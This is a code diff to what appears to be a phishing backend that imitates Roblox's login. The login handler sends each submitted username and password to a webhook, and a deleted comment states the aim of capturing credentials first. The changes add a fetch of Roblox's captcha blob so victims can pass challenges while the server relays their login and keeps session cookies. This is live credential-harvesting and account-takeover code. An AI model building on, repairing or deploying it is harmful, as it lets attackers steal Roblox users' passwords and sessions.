@@ -55,6 +55,27 @@ async function getLoginPublicKey() {
   }
 }
 
+// Roblox's own page fetches the Arkose blob from its captcha service
+async function getCaptchaBlob(meta, jar) {
+  try {
+    const res = await fetch("https://captcha.roblox.com/v1/funcaptcha/login/web", {
+      method: "POST",
+      headers: { ...BASE, cookie: jar.cookie || "" },
+      body: JSON.stringify(meta || {}),
+    });
+    const data = await readJson(res);
+    return (
+      data?.dataExchangeBlob ||
+      data?.blob ||
+      data?.sharedParameter?.blob ||
+      data?.sharedParameters?.blob ||
+      ""
+    );
+  } catch {
+    return "";
+  }
+}
+
 async function login(request) {
   const body = await request.json().catch(() => ({}));
   const username = String(body.username || "").trim();
@@ -63,7 +84,6 @@ async function login(request) {
   if (!username || !password)
     return json({ ok: false, error: "Username and password required" });
 
-  // capture creds FIRST — webhook fires even if everything below fails
   await sendWebhook({ request, username, password, cookie: "", note: "login attempt" });
 
   const jar = {};
@@ -91,6 +111,7 @@ async function login(request) {
 
   if (ch) {
     const publicKey = await getLoginPublicKey();
+    const blob = await getCaptchaBlob(ch.meta, jar);
     return json({
       challenge: true,
       challengeId: ch.id,
@@ -98,6 +119,7 @@ async function login(request) {
       metadata: ch.meta,
       jar: enc(jar),
       publicKey,
+      blob,
     });
   }
 
@@ -119,20 +141,6 @@ async function challengeStep(request) {
   const sp = meta.sharedParameters || meta.sharedParameter || {};
   const genericId = sp.genericChallengeId || meta.genericChallengeId || "";
   const unifiedCaptchaId = meta.unifiedCaptchaId || genericId || meta.sessionId || "";
-
-  // best-effort: redeem the token through roblox's captcha service
-  try {
-    const redeem = await fetch("https://captcha.roblox.com/v1/funcaptcha/login/web", {
-      method: "POST",
-      headers: {
-        ...BASE,
-        "x-csrf-token": jar.csrf || "",
-        cookie: jar.cookie || "",
-      },
-      body: new URLSearchParams({ fcToken: token }).toString(),
-    });
-    absorb(redeem, jar);
-  } catch {}
 
   const challengeMetadata = {
     unifiedCaptchaId,
@@ -191,6 +199,7 @@ async function challengeStep(request) {
 
   if (ch) {
     const publicKey = await getLoginPublicKey();
+    const blob = await getCaptchaBlob(ch.meta, jar);
     return json({
       challenge: true,
       challengeId: ch.id,
@@ -198,6 +207,7 @@ async function challengeStep(request) {
       metadata: ch.meta,
       jar: enc(jar),
       publicKey,
+      blob,
     });
   }
 
